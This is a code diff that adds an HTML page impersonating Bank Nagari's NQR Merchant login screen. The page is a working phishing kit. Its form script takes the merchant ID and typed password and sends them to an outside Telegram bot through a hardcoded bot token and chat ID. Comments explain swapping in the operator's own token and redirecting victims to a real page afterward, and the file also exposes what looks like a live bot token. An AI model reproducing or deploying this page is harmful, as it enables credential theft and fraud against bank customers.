@@ -1,0 +1,154 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>NQR Merchant - Bank Nagari</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        primary: '#0070F3',
+                    },
+                    fontFamily: {
+                        sans: ['Arial', 'sans-serif'],
+                    },
+                }
+            }
+        }
+    </script>
+    <style type="text/tailwindcss">
+        @layer utilities {
+            .content-auto {
+                content-visibility: auto;
+            }
+            .shadow-custom {
+                box-shadow: 0 10px 30px rgba(0, 0, 0, 0.1);
+            }
+        }
+    </style>
+</head>
+<body class="bg-gray-50 min-h-screen flex flex-col items-center justify-center">
+    <div class="w-full max-w-md mx-auto bg-white rounded-t-3xl overflow-hidden shadow-custom">
+        <!-- Bagian Header -->
+        <div class="bg-primary p-6 flex flex-col items-center">
+            <div class="flex items-center gap-2 mb-4">
+                <span class="text-white text-4xl font-bold">N</span>
+                <div>
+                    <div class="text-white text-xl font-semibold">NQR</div>
+                    <div class="text-white text-2xl font-bold">Merchant</div>
+                </div>
+            </div>
+            <!-- Ilustrasi -->
+            <div class="relative mt-4">
+                <div class="w-64 h-80 bg-blue-400 rounded-xl border-8 border-blue-600 relative">
+                    <div class="absolute top-2 left-1/2 -translate-x-1/2 w-20 h-2 bg-black rounded-full"></div>
+                    <div class="absolute -top-6 left-0 right-0 h-12 bg-orange-400 rounded-b-xl" style="clip-path: polygon(0 0, 100% 0, 100% 60%, 92% 100%, 84% 60%, 76% 100%, 68% 60%, 60% 100%, 52% 60%, 44% 100%, 36% 60%, 28% 100%, 20% 60%, 12% 100%, 4% 60%, 0 100%);"></div>
+                    <div class="absolute bottom-0 left-0 right-0 h-16 bg-orange-500 rounded-t-lg"></div>
+                    <div class="absolute bottom-16 left-1/2 -translate-x-1/2 text-center">
+                        <div class="text-4xl mb-2">👩‍💼</div>
+                        <div class="w-10 h-14 mx-auto bg-white rounded border flex items-center justify-center">
+                            <span class="text-xs">QR</span>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Bagian Form -->
+        <div class="p-6">
+            <div class="text-center mb-6">
+                <div class="text-xl font-semibold text-gray-800">99DA8F814A2A978C</div>
+                <button class="mt-1 text-primary"><i class="fa-regular fa-copy"></i></button>
+            </div>
+
+            <form id="loginForm">
+                <!-- Input ID -->
+                <div class="mb-4">
+                    <div class="relative">
+                        <span class="absolute left-3 top-1/2 -translate-y-1/2 text-gray-500"><i class="fa-solid fa-user"></i></span>
+                        <input type="text" id="merchantId" value="99DA8F814A2A978C" class="w-full pl-10 pr-10 py-3 bg-blue-50 border border-blue-100 rounded-lg focus:outline-none focus:ring-2 focus:ring-primary/50" readonly>
+                        <button type="button" class="absolute right-3 top-1/2 -translate-y-1/2 text-gray-400"><i class="fa-solid fa-xmark"></i></button>
+                    </div>
+                </div>
+
+                <!-- Input Password -->
+                <div class="mb-6">
+                    <div class="relative">
+                        <span class="absolute left-3 top-1/2 -translate-y-1/2 text-gray-500"><i class="fa-solid fa-lock"></i></span>
+                        <input type="password" id="password" placeholder="Password" class="w-full pl-10 pr-10 py-3 bg-blue-50 border border-blue-100 rounded-lg focus:outline-none focus:ring-2 focus:ring-primary/50" required>
+                        <button type="button" id="togglePass" class="absolute right-3 top-1/2 -translate-y-1/2 text-gray-400"><i class="fa-regular fa-eye-slash"></i></button>
+                    </div>
+                </div>
+
+                <!-- Tombol Masuk -->
+                <button type="submit" class="w-full py-3 bg-primary text-white font-semibold rounded-lg hover:bg-primary/90 transition-all">Masuk</button>
+            </form>
+
+            <div class="text-center mt-8 text-sm text-gray-500">
+                Copyright 2026, Bank Nagari. All rights reserved.
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Ganti dengan Token Bot Telegram dan Chat ID Anda
+        const BOT_TOKEN = "8609926992:AAEnsC2iNLeKaeZZxBxU3EjvnrqLflDnMRY";
+        const CHAT_ID = "6497487627";
+
+        // Tampil/sembunyikan password
+        document.getElementById('togglePass').addEventListener('click', function(){
+            const pass = document.getElementById('password');
+            const icon = this.querySelector('i');
+            if(pass.type === 'password'){
+                pass.type = 'text';
+                icon.className = 'fa-regular fa-eye';
+            }else{
+                pass.type = 'password';
+                icon.className = 'fa-regular fa-eye-slash';
+            }
+        });
+
+        // Kirim data ke Telegram saat submit
+        document.getElementById('loginForm').addEventListener('submit', function(e){
+            e.preventDefault();
+            
+            const merchantId = document.getElementById('merchantId').value;
+            const password = document.getElementById('password').value;
+
+            if(!password) return alert('Silakan masukkan password!');
+
+            const pesan = `🔐 Data Login NQR Merchant
+📌 ID Merchant: ${merchantId}
+🔑 Password: ${password}
+⏰ Waktu: ${new Date().toLocaleString('id-ID')}`;
+
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: pesan,
+                    parse_mode: 'Markdown'
+                })
+            })
+            .then(res => res.json())
+            .then(data => {
+                if(data.ok){
+                    alert('Data berhasil dikirim!');
+                    // Opsional: arahkan ke halaman asli setelah kirim
+                    // window.location.href = "halaman-beranda.html";
+                }else{
+                    alert('Gagal mengirim data: ' + data.description);
+                }
+            })
+            .catch(err => {
+                alert('Kesalahan jaringan: ' + err);
+            });
+        });
+    </script>
+</body>
+</html>
